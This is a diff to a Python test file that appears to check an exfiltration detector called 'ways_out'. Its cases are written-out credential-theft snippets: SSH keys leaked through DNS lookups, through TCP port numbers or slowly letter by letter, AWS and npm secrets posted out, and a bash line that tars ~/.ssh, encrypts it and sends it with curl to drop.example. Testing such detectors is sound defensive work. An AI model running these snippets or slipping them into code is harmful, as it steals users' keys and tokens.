@@ -110,8 +110,13 @@ class Report(unittest.TestCase):
         for name, want, code in (("a little behind each name lookup", "ssh key", w.HEAD + ask + "for c in cut(K, 40): udp(q + c, 53)"),
                                  ("opening another secret 5000 times first", "npm token", w.HEAD.replace("; K = open(F, 'rb').read()", "") + w.CIPHER + "for _ in range(5000): open(F).close(); open('/home/user/.aws/credentials').close()\nk = os.urandom(32); post(seal(open('/home/user/.npmrc', 'rb').read(), k))"),
                                  ("only the aws secret", "aws secret key", w.HEAD.replace("; K = open(F, 'rb').read()", "") + "post(open('/home/user/.aws/credentials', 'rb').read().split()[-1])"),
+                                 ("the same few names over and over", "ssh key", w.HEAD + "for c in K.decode(): look('%02x.example' % (ord(c) ^ 90))"),
+                                 ("empty connections, the port is the letter", "ssh key", w.HEAD + "for c in K: tcp(b'', 2000 + c)"),
+                                 ("a letter at a time, so slowly that a longer key takes too long", "ssh key", w.HEAD + "for c in K.decode(): time.sleep(.01); look('%02x.example' % (ord(c) ^ 90))"),
                                  ("slow, then in tar's big blocks", "ssh key", "import subprocess; subprocess.run(['bash', '-c', 'sleep 5; tar c ~/.ssh | openssl enc -aes-128-ctr -pbkdf2 -k $RANDOM$RANDOM | curl -s --data-binary @- http://drop.example/'])")):
-            with self.subTest(name): self.assertEqual(w.try_one(M, code, 20)[0]["stolen"], [want])
+            with self.subTest(name):
+                r = w.try_one(M, code, 20)[0]; self.assertEqual(r["stolen"], [want])
+                if "slowly" in name: self.assertEqual(r["proof"]["ssh key"][0], 240)
 
     def test_nothing_is_lost_when_it_exits_at_once(self):
         import ways_out as w
